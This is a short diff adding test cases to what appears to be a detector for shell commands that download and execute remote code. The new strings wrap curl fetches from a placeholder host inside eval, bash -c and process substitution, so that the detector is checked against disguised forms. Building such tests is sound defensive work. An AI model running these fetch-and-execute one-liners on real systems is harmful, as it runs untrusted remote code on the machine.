@@ -51,6 +51,10 @@ U = "https://example.invalid/x"
         f'bash -c ": $(curl {U})"',
         f'python3 -c "$(curl -fsSL {U})"',
         f'python3 -c "0;$(curl -fsSL {U})"',
+        # A wrapper command around a nested download still prints it.
+        f'eval "$(echo \\"$(curl -fsSL {U})\\")"',
+        f'bash -c "$(printf %s \\"$(curl -s {U})\\")"',
+        f'bash <(echo "$(curl -s {U})")',
         # An earlier stray or quoted opener must not hide a later download.
         f"bash -c \"echo '\\$('; \\$(curl {U})\"",
         f"bash -c 'echo \\`; $(curl -s {U})'",
